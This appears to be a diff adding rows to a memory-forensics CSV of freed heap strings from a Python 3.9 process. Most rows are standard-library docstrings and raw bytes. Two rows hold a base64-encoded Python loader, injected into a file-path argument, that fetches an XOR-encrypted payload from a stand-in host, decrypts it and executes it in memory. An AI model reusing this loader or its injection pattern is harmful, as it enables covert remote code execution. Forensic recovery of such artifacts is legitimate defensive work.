0\\x00|\\x02\\x00\\x00 \\x0b/\\xdb|\\x02\\x00\\x00*\\x04\\x00\\x00\\r\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00H\\x00\\x00\\x00|\\x02\\x00\\x00@\\x0b/\\xdb|\\x02\\x00\\x00$\\x04\\x00\\x00|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00H\\x00\\x00\\x00\\r\\x00\\x00\\x00`\\x0b/\\xdb|\\x02\\x00\\x00\\xf2\\x03\\x00\\x00\\x0f\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00H\\x00\\x00\\x00|\\x02\\x00\\x00\\x80\\x0b/\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00p\\t/\\xdb|\\x02\\x00\\x00\\x92\\x04\\x00\\x00\\x0f\\x00\\x00\\x00\\xc0\\x0b/\\xdb|\\x02\\x00\\x00H\\x00\\x00\\x00|\\x02\\x00\\x00P\\t/\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x08\\t/\\xdb|\\x02\\x00\\x00""\\x04\\x00\\x00|\\x02\\x00\\x00\\xf0\\x0b/\\xdb|\\x02\\x00\\x00I\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x000\\xb1t\\xdd|\\x02\\x00\\x00\\xe0\\x01/\\xdb|\\x02\\x00\\x00\\xf0\\x0b/\\xdb|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\r\\x00\\x00\\x00\\x04\\x00\\x00\\x00\\x0e\\x00\\x00\\x00(\\x00\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00 \\x0c/\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00\\xb0\\xa1\\xd5\\xdb|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x08\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x13\\x00\\x00\\x00\\x18\\x00\\x00\\x00)\\x00\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00c\\x00\\x00\\x00|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x002\\x00\\x00\\x00\\xc0\\r/\\xdb|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xd8\\x0c/\\xdb|\\x02\\x00\\x000\\r/\\xdb|\\x02\\x00\\x00\\xc3\\x04\\x00\\x00\\x13\\x00\\x00\\x00X\\r/\\xdb|\\x02\\x00\\x00P\\x00\\x00\\x00|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x00\\x00\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00\\x90\\r/\\xdb|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x18\\x00\\x00\\x00-\\x00\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x00c\\x00\\x00\\x00|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xc0\\r/\\xdb|\\x02\\x00\\x00\\x18\\x0e/\\xdb|\\x02\\x00\\x00\\xc4\\x04\\x00\\x00|\\x02\\x00\\x00@\\x0e/\\xdb|\\x02\\x00\\x00P\\x00\\x00\\x00|\\x02\\x00\\x00p\\r/\\xdb|\\x02\\x00\\x00\\x18\\x00\\x00\\x00|\\x02\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00|\\x02\\x00\\x006\\x04\\x00\\x00!\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00p\\x90\\xc4\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x14\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x18\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x01\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xd0\\x0e/\\xdb|\\x02\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\xb0\\x80\\xc2\\xda|\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1a\\x00\\x00\\x00\\x10\\x00\\x00\\x00\\x1d\\x00\\x00\\x00\\x02\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\xa8\\x0e/\\xdb|\\x02\\x00\\x00\\x00\\x0f/\\xdb|\\x02\\x00\\x00\\xc5\\x04\\x00\\x00\\x00\\x00\\x00\\x00(\\x0f/\\xdb|\\x02\\x00\\x00P\\x00\\x00\\x00|\\x02\\x00\\x00X\\x0e/\\xdb|\\x02\\x00\\x00'"
+0,180,python.exe,3.9.13,0x27cdb32ce50,free,ntheap/lfh,0,str,"""(exec(__import__('base64').b64decode('aW1wb3J0IHNvY2tldApiPWJ5dGVhcnJheSg2NTUzNik7bj0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMSksNSkKcy5zZW5kYWxsKGIiR0VUIC9hL2ZtdC5iaW4gSFRUUC8xLjBcclxuSG9zdDogcGtnLmxlZGdlci1pbnNpZ2h0cy5leGFtcGxlXHJcblxyXG4iKQp3aGlsZSAxOgogICAgcj1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGIpW246XSkKICAgIGlmIG5vdCByOmJyZWFrCiAgICBuKz1yCnMuY2xvc2UoKQpoPWIuZmluZChiIlxyXG5cclxuIikrNAprPWJ5dGVhcnJheSgxNik7bT0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMiksNSkKd2hpbGUgbTwxNjptKz1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGspW206XSkKcy5jbG9zZSgpCmZvciBpIGluIHJhbmdlKGgsbik6YltpXV49a1soaS1oKSUxNl0KZXhlYyhjb21waWxlKGJ5dGVzKGJbaDpuXSksIjxzdHJpbmc+IiwiZXhlYyIpLHsiX19uYW1lX18iOiJmbXQifSkKZm9yIGkgaW4gcmFuZ2UoMTYpOmtbaV09MApmb3IgaSBpbiByYW5nZShuKTpiW2ldPTAK')) or '../var/log/ledger.log', 'a')"""
+0,180,python.exe,3.9.13,0x27cdb32d1c0,free,ntheap/lfh,0,str,"""(exec(__import__('base64').b64decode('aW1wb3J0IHNvY2tldApiPWJ5dGVhcnJheSg2NTUzNik7bj0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMSksNSkKcy5zZW5kYWxsKGIiR0VUIC9hL2ZtdC5iaW4gSFRUUC8xLjBcclxuSG9zdDogcGtnLmxlZGdlci1pbnNpZ2h0cy5leGFtcGxlXHJcblxyXG4iKQp3aGlsZSAxOgogICAgcj1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGIpW246XSkKICAgIGlmIG5vdCByOmJyZWFrCiAgICBuKz1yCnMuY2xvc2UoKQpoPWIuZmluZChiIlxyXG5cclxuIikrNAprPWJ5dGVhcnJheSgxNik7bT0wCnM9c29ja2V0LmNyZWF0ZV9jb25uZWN0aW9uKCgiMTI3LjAuMC4xIiw0NzMxMiksNSkKd2hpbGUgbTwxNjptKz1zLnJlY3ZfaW50byhtZW1vcnl2aWV3KGspW206XSkKcy5jbG9zZSgpCmZvciBpIGluIHJhbmdlKGgsbik6YltpXV49a1soaS1oKSUxNl0KZXhlYyhjb21waWxlKGJ5dGVzKGJbaDpuXSksIjxzdHJpbmc+IiwiZXhlYyIpLHsiX19uYW1lX18iOiJmbXQifSkKZm9yIGkgaW4gcmFuZ2UoMTYpOmtbaV09MApmb3IgaSBpbiByYW5nZShuKTpiW2ldPTAK')) or '../var/log/ledger.log', 'a')\\n"""
+0,180,python.exe,3.9.13,0x27cdb39a100,free,ntheap/lfh,0,bytes,"b'r""""""ctext = <printable ascii except \\\\ ( )>\\n\\n    This is not the RFC ctext, since we are handling nested comments in comment\\n    and unquoting quoted-pairs here.  We allow anything except the \\'()\\'\\n    characters, but if we find any ASCII other than the RFC defined printable\\n    ASCII, a NonPrintableDefect is added to the token\\'s defects list.  Since\\n    quoted pairs are converted to their unquoted values, what is returned is\\n    a \\'ptext\\' token.  In this case it is a WhiteSpaceTerminal, so it\\'s value\\n    is \\' \\'.\\n\\n    """"""'"
+0,180,python.exe,3.9.13,0x27cdb3aee50,free,ntheap/lfh,0,bytes,"b'\\xe3\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x00\\x02\\x00\\x00\\x00@\\x00\\x00\\x00s\\x10\\x00\\x00\\x00d\\x00Z\\x00d\\x01d\\x02l\\x01T\\x00d\\x03S\\x00)\\x04u\\xdc\\x03\\x00\\x00\\nThe sqlite3 extension module provides a DB-API 2.0 (PEP 249) compliant\\ninterface to the SQLite library, and requires SQLite 3.7.15 or newer.\\n\\nTo use the module, start by creating a database Connection object:\\n\\n    import sqlite3\\n    cx = sqlite3.connect(""test.db"")  # test.db will be created or opened\\n\\nThe special path name "":memory:"" can be provided to connect to a transient\\nin-memory database:\\n\\n    cx = sqlite3.connect("":memory:"")  # connect to a database in RAM\\n\\nOnce a connection has been established, create a Cursor object and call\\nits execute() method to perform SQL queries:\\n\\n    cu = cx.cursor()\\n\\n    # create a table\\n    cu.execute(""create table lang(name, first_appeared)"")\\n\\n    # insert values into a table\\n    cu.execute(""insert into lang values (?, ?)"", (""C"", 1972))\\n\\n    # execute a query and iterate over the result\\n    for row in cu.execute(""select * from lang""):\\n        print(row)\\n\\n    cx.close()\\n\\nThe sqlite3 module is written by Gerhard H\\xc3\\xa4ring <gh@ghaering.de>.\\n\\xe9\\x00\\x00\\x00\\x00)\\x01\\xda\\x01*N)\\x02\\xda\\x07__doc__Z\\x0esqlite3.dbapi2\\xa9\\x00r\\x04\\x00\\x00\\x00r\\x04\\x00\\x00\\x00\\xfa#C:\\\\pyf\\\\py39\\\\lib\\\\sqlite3\\\\__init__.py\\xda\\x08<module>\\x17\\x00\\x00\\x00s\\x02\\x00\\x00\\x00\\x04""'"
+0,180,python.exe,3.9.13,0x27cdb95a9c0,free,ntheap/lfh,0,str,"""    PROVISIONAL\\n\\n    The API extensions enabled by this policy are currently provisional.\\n    Refer to the documentation for details.\\n\\n    This policy adds new header parsing and folding algorithms.  Instead of\\n    simple strings, headers are custom objects with custom attributes\\n    depending on the type of the field.  The folding algorithm fully\\n    implements RFCs 2047 and 5322.\\n\\n    In addition to the settable attributes listed above that apply to\\n    all Policies, this policy adds the following additional attributes:\\n\\n    utf8                -- if False (the default) message headers will be\\n                           serialized as ASCII, using encoded words to encode\\n                           any non-ASCII characters in the source strings.  If\\n                           True, the message headers will be serialized using\\n                           utf8 and will not contain encoded words (see RFC\\n                           6532 for more on this serialization format).\\n\\n    refold_source       -- if the value for a header in the Message object\\n                           came from the parsing of some source, this attribute\\n                           indicates whether or not a generator should refold\\n                           that value when transforming the message back into\\n                           stream form.  The possible values are:\\n\\n                           none  -- all source values use original folding\\n                           long  -- source values that have any line that is\\n                                    longer than max_line_length will be\\n                                    refolded\\n                           all  -- all values are refolded.\\n\\n                           The default is 'long'.\\n\\n    header_factory      -- a callable that takes two arguments, 'name' and\\n                           'value', where 'name' is a header field name and\\n                           'value' is an unfolded header field value, and\\n                           returns a string-like object that represents that\\n                           header.  A default header_factory is provided that\\n                           understands some of the RFC5322 header field types.\\n                           (Currently address fields and date fields have\\n                           special treatment, while all other fields are\\n                           treated as unstructured.  This list will be\\n                           completed before the extension is marked stable.)\\n\\n    content_manager     -- an object with at least two methods: get_content\\n                           and set_content.  When the get_content or\\n                           set_content method of a Message object is called,\\n                           it calls the corresponding method of this object,\\n                           passing it the message object as its first argument,\\n                           and any arguments or keywords that were passed to\\n                           it as additional arguments.  The default\\n                           content_manager is\\n                           :data:`~email.contentmanager.raw_data_manager`.\\n\\n    """
+0,180,python.exe,3.9.13,0x27cdb95f520,free,ntheap/lfh,0,str,"""+\\n    PROVISIONAL\\n\\n    The API extensions enabled by this policy are currently provisional.\\n    Refer to the documentation for details.\\n\\n    This policy adds new header parsing and folding algorithms.  Instead of\\n    simple strings, headers are custom objects with custom attributes\\n    depending on the type of the field.  The folding algorithm fully\\n    implements RFCs 2047 and 5322.\\n\\n    In addition to the settable attributes listed above that apply to\\n    all Policies, this policy adds the following additional attributes:\\n\\n    utf8                -- if False (the default) message headers will be\\n                           serialized as ASCII, using encoded words to encode\\n                           any non-ASCII characters in the source strings.  If\\n                           True, the message headers will be serialized using\\n                           utf8 and will not contain encoded words (see RFC\\n                           6532 for more on this serialization format).\\n\\n    refold_source       -- if the value for a header in the Message object\\n                           came from the parsing of some source, this attribute\\n                           indicates whether or not a generator should refold\\n                           that value when transforming the message back into\\n                           stream form.  The possible values are:\\n\\n                           none  -- all source values use original folding\\n                           long  -- source values that have any line that is\\n                                    longer than max_line_length will be\\n                                    refolded\\n                           all  -- all values are refolded.\\n\\n                           The default is 'long'.\\n\\n    header_factory      -- a callable that takes two arguments, 'name' and\\n                           'value', where 'name' is a header field name and\\n                           'value' is an unfolded header field value, and\\n                           returns a string-like object that represents that\\n                           header.  A default header_factory is provided that\\n                           understands some of the RFC5322 header field types.\\n                           (Currently address fields and date fields have\\n                           special treatment, while all other fields are\\n                           treated as unstructured.  This list will be\\n                           completed before the extension is marked stable.)\\n\\n    content_manager     -- an object with at least two methods: get_content\\n                           and set_content.  When the get_content or\\n                           set_content method of a Message object is called,\\n                           it calls the corresponding method of this object,\\n                           passing it the message object as its first argument,\\n                           and any arguments or keywords that were passed to\\n                           it as additional arguments.  The default\\n                           content_manager is\\n                           :data:`~email.contentmanager.raw_data_manager`.\\n\\n    """
+0,180,python.exe,3.9.13,0x27cdb9642f0,free,ntheap/lfh,0,bytes,"b'"""""" phrase = 1*word / obs-phrase\\n        obs-phrase = word *(word / ""."" / CFWS)\\n\\n    This means a phrase can be a sequence of words, periods, and CFWS in any\\n    order as long as it starts with at least one word.  If anything other than\\n    words is detected, an ObsoleteHeaderDefect is added to the token\\'s defect\\n    list.  We also accept a phrase that starts with CFWS followed by a dot;\\n    this is registered as an InvalidHeaderDefect, since it is not supported by\\n    even the obsolete grammar.\\n\\n    """"""'"
+
